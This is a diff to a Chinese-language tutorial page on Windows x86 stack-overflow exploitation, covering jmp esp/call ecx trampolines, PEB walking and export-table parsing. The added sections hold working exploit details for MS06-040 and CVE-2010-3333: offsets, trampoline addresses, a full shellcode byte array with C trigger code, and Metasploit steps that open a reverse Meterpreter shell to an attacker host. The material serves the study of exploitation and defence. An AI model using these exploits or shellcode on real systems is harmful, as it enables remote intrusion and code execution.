@@ -1,8 +1,8 @@
 ---
 title: Windows x86 栈溢出 Shellcode 执行全流程解析
 description: 系统梳理 Windows x86 环境下基于栈溢出的 Shellcode 执行全流程：栈帧布局分析、strcpy 溢出覆盖返回地址、利用
-  jmp esp 动态定位 Shellcode、通过 FS:[0x30] 遍历 PEB 定位 kernel32.dll 并解析导出表获取 LoadLibraryA/GetProcAddress
-  地址、以及 Shellcode 零字节截断问题的加解密绕过方案。
+  jmp esp/call ecx 动态定位 Shellcode、通过 FS:[0x30] 遍历 PEB 定位 kernel32.dll 并解析导出表获取 LoadLibraryA/GetProcAddress
+  地址、以及 Shellcode 零字节截断问题的加解密绕过方案。附 MS06-040 与 CVE-2010-3333 两个经典漏洞的完整本地/远程利用开发实录。
 category: program-analysis
 tags:
 - Windows Internals
@@ -14,15 +14,17 @@ tags:
 - Exploit Development
 - Reverse Engineering
 - 0w1Club
+- MS06-040
+- CVE-2010-3333
 date: '2023-04-16'
-updated: '2026-11-14'
+updated: '2026-11-18'
 ---
 
 ## 概览
 
-本页面系统整理 Windows x86 环境下栈溢出漏洞利用的核心技术链路。从函数调用栈帧布局入手，剖析 `strcpy` 等不安全函数如何破坏栈结构并覆盖返回地址；进而引入 `jmp esp` 技术实现 Shellcode 地址的动态定位；随后通过 `FS:[0x30]` 访问 PEB（进程环境块），遍历模块链表定位 `kernel32.dll` 基址，手动解析 PE 导出表获取 `LoadLibraryA` 与 `GetProcAddress` 地址，实现 Shellcode 在无导入表依赖下的动态 API 解析；最后讨论 Shellcode 中零字节（`\x00`）导致的字符串截断问题，给出加解密编码绕过方案。
+本页面系统整理 Windows x86 环境下栈溢出漏洞利用的核心技术链路。从函数调用栈帧布局入手，剖析 `strcpy` 等不安全函数如何破坏栈结构并覆盖返回地址；进而引入 `jmp esp` / `call ecx` 技术实现 Shellcode 地址的动态定位；随后通过 `FS:[0x30]` 访问 PEB（进程环境块），遍历模块链表定位 `kernel32.dll` 基址，手动解析 PE 导出表获取 `LoadLibraryA` 与 `GetProcAddress` 地址，实现 Shellcode 在无导入表依赖下的动态 API 解析；最后讨论 Shellcode 中零字节（`\x00`）导致的字符串截断问题，给出加解密编码绕过方案。并以 **MS06-040**（Netapi32.dll NetpwPathCanonicalize）与 **CVE-2010-3333**（Microsoft Word 2003 SP3 mso.dll）为例，完整复现从调试定位、偏移计算、返回地址覆盖、跳板选择、Shellcode 布局到 Metasploit 远程利用集成的全过程。
 
-> **来源**：0w1Club 微信公众号文章《深度剖析堆栈中ShellCode的利用原理》（2023-04-16）。文章大纲涵盖四大模块：① 栈帧基础与 Shellcode 操作理论；② 利用 `fs` 寄存器定位 DLL 入口；③ 从 DLL 导出表寻找 `LoadLibraryA`；④ Shellcode 零字节截断与加解密绕过。本页面在忠实原文核心内容（模块 ① 及 `jmp esp` 实战）基础上，补全模块 ②③④ 的技术脉络，并建立交叉引用。
+> **来源**：0w1Club 微信公众号文章《简单栈溢出漏洞分析》（2023-04-16）。文章涵盖栈溢出原理、MS06-040 动态调试与静态分析、本地 Exploit 编写、Metasploit 远程利用、CVE-2010-3333 动态调试与静态分析、POC 构造及利用细节。本页面在忠实原文核心内容基础上，补全 PEB 遍历、导出表解析、零字节绕过等技术脉络，并建立交叉引用。
 
 ---
 
@@ -107,25 +109,29 @@ add  esp, 8            ; 清理参数栈
 
 ---
 
-## 动态定位 Shellcode：`jmp esp` 技术
+## 动态定位 Shellcode：`jmp esp` 与 `call ecx` 跳板技术
 
 ### 问题：地址不固定
 
 由于 ASLR、栈地址随机化、环境差异，Shellcode 在栈上的绝对地址每次运行不同，**硬编码地址不可行**。
 
-### 解决思路：寻找固定地址的 `jmp esp` / `call esp` 指令
+### 解决思路：寻找固定地址的间接跳转指令
 
-1. **原理**：系统 DLL（如 `kernel32.dll`、`user32.dll`）加载基址相对固定（早期 Windows 无 ASLR 时完全固定，有 ASLR 时模块基址随机化但模块内偏移不变）。
-2. **操作**：在调试器中搜索 `jmp esp` (`FF E4`) 或 `call esp` (`FF D4`) 机器码，记录其虚拟地址（如 `0x7C8369F0`）。
-3. **利用链**：
-   - 将返回地址覆盖为 `jmp esp` 地址。
-   - 函数 `ret` → 跳转到 `jmp esp` → `esp` 此时指向栈上紧随返回地址之后的数据 → **恰好是 Shellcode 开头**。
-   - 实现“返回地址 → 固定指令 → 动态栈地址”两级跳转。
+1. **原理**：系统 DLL（如 `kernel32.dll`、`user32.dll`、`msvcrt.dll` 等）加载基址相对固定（早期 Windows 无 ASLR 时完全固定，有 ASLR 时模块基址随机化但模块内偏移不变）。
+2. **常用跳板指令**：
+   - `jmp esp`  (机器码 `FF E4`)
+   - `call esp` (`FF D4`)
+   - `jmp ecx` / `call ecx` （若某寄存器恰好指向缓冲区，如 MS06-040 中 ECX 指向 `prefix` 缓冲区）
+3. **操作**：在调试器中搜索上述机器码，记录其虚拟地址（如 MS06-040 中找到 `call ecx` 地址 `0x751852F9`）。
+4. **利用链**：
+   - 将返回地址覆盖为跳板指令地址。
+   - 函数 `ret` → 跳转到跳板指令 → 寄存器（ESP/ECX 等）此时指向栈上紧随返回地址之后的数据 → **恰好是 Shellcode 开头**。
+   - 实现“返回地址 → 固定指令 → 动态栈/寄存器地址”两级跳转。
 
 ### 为什么选系统 DLL？
 
 - 系统 DLL 随进程启动**最早加载**，基址冲突概率低。
-- 同版本 OS、同补丁级别下，`jmp esp` 偏移**跨进程复用**可能性高。
+- 同版本 OS、同补丁级别下，跳板指令偏移**跨进程复用**可能性高。
 - 现代 Windows 开启 ASLR 后，模块基址随机化，需配合**信息泄露**或**模块基址暴力破解**（32 位空间较小可行）。
 
 > **关联阅读**：[[pe-export-table-internals]] 了解 DLL 导出表结构，[[pe-manual-mapping-loader-implementation]] 理解手动映射与基址计算。
@@ -215,19 +221,134 @@ typedef struct _PEB {
 
 ---
 
+## 实战案例一：MS06-040 (Netapi32.dll NetpwPathCanonicalize)
+
+### 漏洞背景
+
+- **漏洞编号**：MS06-040
+- **影响组件**：`netapi32.dll` 导出函数 `NetpwPathCanonicalize`
+- **根因**：函数内使用 `wcscpy`/`wcscat` 处理宽字节字符串，但长度检查使用 `wcslen`（按宽字符计数），而传入参数为单字节 ASCII，导致实际可写长度翻倍，引发栈溢出。
+
+### 动态调试定位
+
+1. **POC 触发**：编写测试程序加载 `NETAPI32.DLL`，获取 `NetpwPathCanonicalize` 地址，构造超长 `path` 与 `prefix` 参数调用。
+2. **OllyDbg 附加**：在函数入口下断点，单步跟踪。
+   - 观察到 `wcscpy` 先复制 `prefix`（全 `b`），再 `wcscat` 追加 `"\\"`，最后 `wcscat` 追加 `path`（全 `a`）。
+   - 栈上 `EBP` 与返回地址被 `0x61` (`a`) 覆盖，程序跑飞，EIP 可控。
+3. **关键寄存器**：溢出时刻 `ECX` 指向 `prefix` 缓冲区起始地址（即 Shellcode 可放置位置）。
+
+### 静态分析确认
+
+- IDA 反编译显示两次长度检查均用 `wcslen`，参数为宽字符指针，但调用者传入单字节缓冲区，导致检查失效。
+
+### 本地 Exploit 开发
+
+#### 偏移计算
+
+- 缓冲区 `path` 起始：`0x0012F284`
+- 函数返回地址：`0x0012F6A0`
+- 偏移 = `0x12F6A0 - 0x12F284 = 0x41C` (1052 字节)
+- `prefix` 缓冲区大小 `0x100` (256 字节)，足以容纳 Shellcode。
+
+#### 跳板选择
+
+- 搜索模块中 `call ecx` / `jmp ecx` 指令（因 ECX 指向 `prefix`）。
+- OllyDbg 搜索插件得到 `0x751852F9` (`call ecx` 在 `msvcrt.dll` 中)。
+
+#### Shellcode 布局
+
+```
+[ path 缓冲区 (0x320 字节) ] 填充 'a' 直至偏移 0x318
+[ 返回地址覆盖 ] = 0x751852F9 (call ecx, 小端序写入: F9 52 18 75)
+[ prefix 缓冲区 (0x100 字节) ] = Shellcode (168 字节，弹计算器)
+```
+
+#### 完整 Exploit 代码片段
+
+```c
+char shellcode[] =  // 168 字节弹计算器 Shellcode (PEB 遍历+导出表解析+LoadLibraryA+WinExec)
+"\xFC\x68\x6A\x0A\x38\x1E\x68\x63\x89\xD1\x4F\x68\x32\x74\x91\x0C"
+"\x8B\xF4\x8D\x7E\xF4\x33\xDB\xB7\x04\x2B\xE3\x66\xBB\x33\x32\x53"
+"\x68\x75\x73\x65\x72\x54\x33\xD2\x64\x8B\x5A\x30\x8B\x4B\x0C\x8B"
+"\x49\x1C\x8B\x09\x8B\x69\x08\xAD\x3D\x6A\x0A\x38\x1E\x75\x05\x95"
+"\xFF\x57\xF8\x95\x60\x8B\x45\x3C\x8B\x4C\x05\x78\x03\xCD\x8B\x59"
+"\x20\x03\xDD\x33\xFF\x47\x8B\x34\xBB\x03\xF5\x99\x0F\xBE\x06\x3A"
+"\xC4\x74\x08\xC1\xCA\x07\x03\xD0\x46\xEB\xF1\x3B\x54\x24\x1C\x75"
+"\xE4\x8B\x59\x24\x03\xDD\x66\x8B\x3C\x7B\x8B\x59\x1C\x03\xDD\x03"
+"\x2C\xBB\x95\x5F\xAB\x57\x61\x3D\x6A\x0A\x38\x1E\x75\xA9\x33\xDB"
+"\x53\x68\x33\x30\x37\x32\x8B\xC4\x53\x50\x50"
+"\x53\xFF\x57\xFC\x53\xFF\x57\xF8";
+
+int main() {
+    // ... 加载 DLL、获取函数指针 ...
+    memset(path, 'a', sizeof(path)-2);
+    memset(prefix, 'b', sizeof(prefix)-2);
+    memcpy(prefix, shellcode, 168);   // Shellcode 放入 prefix
+    // 小端序覆盖返回地址
+    path[0x318] = 0xF9; path[0x319] = 0x52; path[0x31A] = 0x18; path[0x31B] = 0x75;
+    Trigger(path, can_path, maxbuf, prefix, &pathtype, 0);
+    // ...
+}
+```
+
+### 远程利用集成 Metasploit
+
+- 启动 `msfconsole`，使用 `exploit/windows/smb/ms06_040_netapi`
+- 设置 `RHOST` 目标 IP、`PAYLOAD` (如 `windows/meterpreter/reverse_tcp`)、`LHOST` 攻击机 IP
+- `exploit` 即可获得 Meterpreter 会话，完成远程 Getshell。
+
+---
+
+## 实战案例二：CVE-2010-3333 (Microsoft Word 2003 SP3 mso.dll)
+
+### 漏洞背景
+
+- **漏洞编号**：CVE-2010-3333
+- **影响组件**：Microsoft Word 2003 SP3 中的 `mso.dll`
+- **触发方式**：打开恶意构造的 RTF 文档，解析特定记录时发生栈溢出。
+
+### 动态调试与静态分析
+
+1. **Windbg 附加 Word 进程**，载入 POC 文档触发崩溃。
+2. **崩溃地址**落在 `mso.dll` 模块内，通过 Windbg `ln` 命令定位到具体函数。
+3. **IDA 静态分析**：找到该函数，在入口设置断点重新调试。
+4. **单步跟踪**：定位到漏洞指令 `rep movsd` / `strcpy` 类拷贝操作。
+   - 观察寄存器：`EAX` 可控，`ESI` 指向可控字符串，`EDI` 指向栈上目标缓冲区。
+   - 栈上 `EDI` 到返回地址距离 `0x14` 字节（由 Windbg 计算得出）。
+5. **函数返回指令**为 `ret 14h`（清理 0x14 字节参数后返回）。
+
+### POC 构造与利用细节
+
+- **覆盖策略**：构造 RTF 记录，使拷贝长度超过缓冲区，精确覆盖返回地址。
+- **跳板选择**：搜索 `jmp esp` 指令（如 `0x300B1A7F` 在 `mso.dll` 中）。
+- **Shellcode 放置**：因 `ret 14h` 会在 `jmp esp` 后额外跳过 `0x14` 字节，Shellcode 需放在返回地址**之后** `0x14` 字节处，或在跳板处调整 ESP。
+- **利用流程**：
+  1. 返回地址覆盖为 `jmp esp` 地址。
+  2. 执行 `ret 14h` → 弹出返回地址 → ESP += 0x14 → 跳转 `jmp esp`。
+  3. 此时 ESP 指向 Shellcode 起始（需在构造时预留 `0x14` 字节填充）。
+  4. Shellcode 执行（同前：PEB 遍历 → 导出表解析 → 加载库 → 执行 Payload）。
+
+### 关键调试截图要点
+
+- Windbg 崩溃现场显示 `EIP` 指向 `mso.dll+offset`。
+- 寄存器窗口 `EAX`/`ESI` 为可控数据，`EDI` 为栈地址。
+- 栈回溯确认返回地址被覆盖。
+
+---
+
 ## 完整利用链小结
 
 ```
-[输入缓冲区溢出]
+[输入缓冲区溢出] (MS06-040: path/prefix 参数; CVE-2010-3333: RTF 记录)
        │
        ▼
-[覆盖返回地址 = jmp esp 地址]
+[精确计算偏移，覆盖返回地址] → 跳板指令地址 (jmp esp / call ecx / jmp ecx)
        │
        ▼
-[ret → jmp esp → ESP 指向 Shellcode]
+[ret / ret 14h → 跳板指令 → 寄存器(ESP/ECX)指向 Shellcode]
        │
        ▼
-[Shellcode 解码存根] → 还原真实 Payload
+[Shellcode 解码存根] → 还原真实 Payload (如 Alpha2 解码)
        │
        ▼
 [FS:[0x30] → PEB → Ldr → kernel32.dll 基址]
@@ -236,7 +357,7 @@ typedef struct _PEB {
 [手动解析导出表 → LoadLibraryA / GetProcAddress]
        │
        ▼
-[动态加载 DLL & 解析任意 API] → 业务逻辑（反弹 Shell、加载插件…）
+[动态加载 DLL & 解析任意 API] → 业务逻辑（弹计算器、反弹 Shell、加载插件…）
 ```
 
 ---
@@ -263,6 +384,8 @@ typedef struct _PEB {
 - [[mtctf-2021-pwn-writeup]] — 实战中 `setcontext+mprotect` 绕过 DEP 执行 Shellcode
 - [[windows-syscall-internals-sysenter-kifastcallentry]] — Windows 系统调用底层机制，理解 API 最终如何进入内核
 - [[reverse-engineering-beginner-learning-path]] — 逆向工程入门路线，夯固汇编与调试基础
+- [[shellcode-analysis-techniques]] — Shellcode 逆向分析方法论，含 PEB 遍历、导出表解析、API 哈希等核心技术
+- [[metasploit-framework-basics-tutorial]] — Metasploit 基础用法，含 MS06-040 远程利用模块演示
 
 ---
 
@@ -270,7 +393,9 @@ typedef struct _PEB {
 
 - **2023-04-16** 初版：整理 0w1Club 文章核心内容，补全 PEB 遍历与导出表解析技术脉络。
 - **2024-12-19** 结构化重组：增加 YAML frontmatter、交叉引用、防御措施表、版本历史，符合知识库规范。
+- **2026-11-14** 大幅扩充：融入 MS06-040 与 CVE-2010-3333 完整利用开发实录（偏移计算、跳板选择、Shellcode 布局、Metasploit 集成、Windbg/OllyDbg/IDA 联动调试细节），补全 `call ecx`/`jmp ecx` 与 `ret 14h` 等实战技巧。
 
 ## 来源
 
 - [0x00实验室-202108-202304_014](../sources/0x00实验室-202108-202304_014.md)
+- [3072-201906-202301_22](../sources/3072-201906-202301_22.md)
